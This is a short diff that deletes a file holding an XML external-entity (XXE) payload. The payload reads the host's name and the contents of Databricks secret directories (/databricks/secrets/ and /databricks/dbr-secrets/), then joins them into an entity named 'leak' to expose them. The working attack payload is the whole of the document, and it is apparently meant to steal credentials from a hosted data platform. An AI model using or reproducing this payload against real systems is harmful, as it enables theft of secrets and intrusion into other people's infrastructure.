@@ -1,1 +1,0 @@
-<!ENTITY % h SYSTEM "file:///etc/hostname"><!ENTITY % a SYSTEM "file:///databricks/secrets/."><!ENTITY % b SYSTEM "file:///databricks/dbr-secrets/."><!ENTITY % e "<!ENTITY leak 'host=%h; | secrets: %a; | dbr-secrets: %b;'>">%e;
